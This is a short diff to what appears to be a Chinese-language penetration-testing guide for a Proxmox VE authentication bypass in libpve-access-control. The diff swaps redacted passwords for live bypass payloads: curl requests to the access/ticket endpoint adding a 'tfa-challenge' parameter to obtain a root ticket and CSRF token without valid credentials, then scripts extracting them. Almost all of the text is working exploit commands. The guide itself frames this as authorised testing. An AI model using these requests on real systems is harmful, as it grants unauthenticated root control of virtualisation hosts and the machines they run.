@@ -79,7 +79,7 @@ dpkg -l libpve-access-control | grep -E '7\.[0-4]|8\.0\.[0-3]'
 # 方法2：无认证探测（授权内直接做）
 # 发送带 tfa-challenge 的登录请求
 curl -sk -X POST "https://TARGET:8006/api2/json/access/ticket" \
-  -d "username=root@pam&password=<REDACTED>" \
+  -d "username=root@pam&password=anything&tfa-challenge=bypass" \
   -w "\nHTTP_CODE: %{http_code}\n"
 
 # 200 OK + 返回 ticket/CSRFPreventionToken → 漏洞存在
@@ -96,7 +96,7 @@ grep -c 'verify_ticket($tfa_challenge, 0, $username)' \
 ```bash
 # Step 1: 获取 root ticket
 RESP=$(curl -sk -X POST "https://TARGET:8006/api2/json/access/ticket" \
-  -d "username=root@pam&password=<REDACTED>")
+  -d "username=root@pam&password=x&tfa-challenge=x")
 
 TICKET=$(echo "$RESP" | python3 -c "import sys,json; print(json.load(sys.stdin)['data']['ticket'])")
 CSRF=$(echo "$RESP" | python3 -c "import sys,json; print(json.load(sys.stdin)['data']['CSRFPreventionToken'])")
